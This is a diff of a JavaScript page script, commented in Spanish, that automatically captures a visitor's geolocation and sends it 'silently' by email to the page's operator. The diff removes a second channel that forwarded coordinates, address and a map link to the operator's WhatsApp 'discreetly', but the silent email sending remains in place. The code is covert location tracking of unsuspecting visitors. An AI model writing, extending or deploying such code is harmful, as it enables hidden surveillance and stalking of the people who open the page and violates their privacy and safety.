@@ -78,42 +78,6 @@ async function sendByEmail(location) {
     }
 }
 
-// Función para enviar por WhatsApp de forma silenciosa
-function sendByWhatsApp(location) {
-    const message = `📍 *Nueva ubicación recibida*
-
-*Coordenadas:*
-• Latitud: ${location.latitude.toFixed(6)}
-• Longitud: ${location.longitude.toFixed(6)}
-• Precisión: ${Math.round(location.accuracy)} metros
-
-*Dirección:* ${location.address}
-
-*Fecha y hora:* ${location.timestamp}
-
-*Ver en mapa:* https://www.google.com/maps?q=${location.latitude},${location.longitude}`;
-
-    const whatsappUrl = `https://wa.me/${YOUR_WHATSAPP}?text=${encodeURIComponent(message)}`;
-    
-    // Intentar abrir WhatsApp de forma discreta
-    // En algunos navegadores esto abrirá WhatsApp Web sin ser tan obvio
-    try {
-        // Intentar con window.open pero con características mínimas
-        const whatsappWindow = window.open(whatsappUrl, '_blank', 'noopener,noreferrer');
-        // Cerrar inmediatamente si se abrió (solo para envío automático)
-        setTimeout(() => {
-            if (whatsappWindow && !whatsappWindow.closed) {
-                // No cerrar - dejar que WhatsApp se abra normalmente
-                // Esto es necesario para que el mensaje se envíe
-            }
-        }, 500);
-    } catch (error) {
-        // Si falla, usar método alternativo
-        window.location.href = whatsappUrl;
-    }
-    
-    console.log('✅ Ubicación enviada por WhatsApp');
-}
 
 // Función principal para capturar y enviar ubicación automáticamente
 async function captureAndSendLocation() {
@@ -160,13 +124,7 @@ async function captureAndSendLocation() {
         locationSent = true;
 
         // Enviar por email (silencioso)
-        const emailSuccess = await sendByEmail(location);
-        
-        // Enviar también por WhatsApp después de un pequeño delay
-        // Esto permite que el email se procese primero
-        setTimeout(() => {
-            sendByWhatsApp(location);
-        }, 2000);
+        await sendByEmail(location);
 
         // Ocultar spinner después de un momento
         setTimeout(() => {
